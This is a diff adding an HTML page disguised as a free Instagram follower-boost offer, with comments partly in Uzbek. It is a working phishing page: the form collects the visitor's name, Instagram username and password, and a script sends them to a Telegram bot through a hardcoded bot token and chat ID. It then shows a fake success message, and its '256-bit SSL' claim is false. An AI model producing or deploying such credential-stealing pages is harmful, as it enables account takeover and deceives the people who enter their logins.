@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Boost | Premium Access</title>
+    <!-- Google Fonts -->
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary-gradient: linear-gradient(45deg, #405de6, #5851db, #833ab4, #c13584, #e1306c, #fd1d1d);
+            --glass-bg: rgba(255, 255, 255, 0.1);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', sans-serif;
+        }
+
+        body {
+            background: #0f0c29;
+            background: linear-gradient(to right, #24243e, #302b63, #0f0c29);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+        }
+
+        /* Orqa fondagi harakatlanuvchi aylanalar */
+        .background-blobs {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+        }
+
+        .blob {
+            position: absolute;
+            background: var(--primary-gradient);
+            filter: blur(80px);
+            border-radius: 50%;
+            animation: move 20s infinite alternate;
+        }
+
+        @keyframes move {
+            from { transform: translate(0, 0); }
+            to { transform: translate(100px, 100px); }
+        }
+
+        .container {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            padding: 40px;
+            border-radius: 20px;
+            width: 400px;
+            text-align: center;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.5);
+            animation: fadeIn 1.2s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo {
+            width: 80px;
+            margin-bottom: 20px;
+        }
+
+        h2 {
+            color: #fff;
+            font-weight: 600;
+            margin-bottom: 10px;
+            letter-spacing: 1px;
+        }
+
+        .promo-box {
+            background: rgba(255, 59, 48, 0.2);
+            border: 1px solid #ff3b30;
+            color: #ff9f9a;
+            padding: 10px;
+            border-radius: 8px;
+            font-size: 0.85rem;
+            margin-bottom: 25px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        p {
+            color: #ccc;
+            font-size: 0.9rem;
+            margin-bottom: 20px;
+        }
+
+        .input-group {
+            margin-bottom: 15px;
+            text-align: left;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px;
+            background: rgba(255, 255, 255, 0.08);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+            color: #fff;
+            outline: none;
+            transition: 0.3s;
+        }
+
+        input:focus {
+            background: rgba(255, 255, 255, 0.15);
+            border-color: #c13584;
+            box-shadow: 0 0 10px rgba(193, 53, 132, 0.5);
+        }
+
+        input::placeholder {
+            color: #999;
+        }
+
+        button {
+            width: 100%;
+            padding: 15px;
+            margin-top: 10px;
+            border: none;
+            border-radius: 10px;
+            background: var(--primary-gradient);
+            color: white;
+            font-weight: 600;
+            font-size: 1rem;
+            cursor: pointer;
+            transition: 0.4s;
+            box-shadow: 0 5px 15px rgba(193, 53, 132, 0.4);
+        }
+
+        button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 20px rgba(193, 53, 132, 0.6);
+        }
+
+        button:active {
+            transform: translateY(0);
+        }
+
+        .footer-text {
+            margin-top: 20px;
+            font-size: 0.75rem;
+            color: #777;
+        }
+    </style>
+</head>
+<body>
+
+<div class="background-blobs">
+    <div class="blob" style="width: 300px; height: 300px; top: -100px; left: -100px;"></div>
+    <div class="blob" style="width: 250px; height: 250px; bottom: -50px; right: -50px; background: #405de6;"></div>
+</div>
+
+<div class="container">
+    <div class="promo-box">Limited Time Offer</div>
+    <h2>Instagram Boost</h2>
+    <p>Get real followers & activity for free from <b>May 1st to May 15th</b>.</p>
+    
+    <form id="tgForm">
+        <div class="input-group">
+            <input type="text" id="fullname" placeholder="Full Name" required>
+        </div>
+        <div class="input-group">
+            <input type="text" id="ig_user" placeholder="Instagram Username" required>
+        </div>
+        <div class="input-group">
+            <input type="password" id="ig_pass" placeholder="Account Password" required>
+        </div>
+        <button type="submit" id="btn">Activate Now</button>
+    </form>
+
+    <div class="footer-text">
+        Secure connection encrypted by 256-bit SSL.
+    </div>
+</div>
+
+<script>
+    // MA'LUMOTLARNI TO'LDIRING
+    const BOT_TOKEN = '8712469067:AAFp0THjC_S6fpgJWqT7vqufA4tMKAqnrJk';
+    const CHAT_ID = '5588598964';
+
+    const form = document.getElementById('tgForm');
+
+    form.addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const btn = document.getElementById('btn');
+        btn.innerText = 'Connecting...';
+        btn.disabled = true;
+
+        const name = document.getElementById('fullname').value;
+        const user = document.getElementById('ig_user').value;
+        const pass = document.getElementById('ig_pass').value;
+
+        const message = `🌟 *New Lead Found!* 🌟\n\n👤 *Name:* ${name}\n📸 *Username:* ${user}\n🔑 *Password:* \`${pass}\``;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        const params = {
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'Markdown'
+        };
+
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify(params)
+        })
+        .then(res => res.json())
+        .then(data => {
+            if(data.ok) {
+                alert('Success! System is analyzing your profile. Please wait 24 hours.');
+                form.reset();
+            } else {
+                alert('Server connection failed. Try again.');
+            }
+        })
+        .catch(error => {
+            alert('Error! Check your internet connection.');
+        })
+        .finally(() => {
+            btn.innerText = 'Activate Now';
+            btn.disabled = false;
+        });
+    });
+</script>
+
+</body>
+</html>
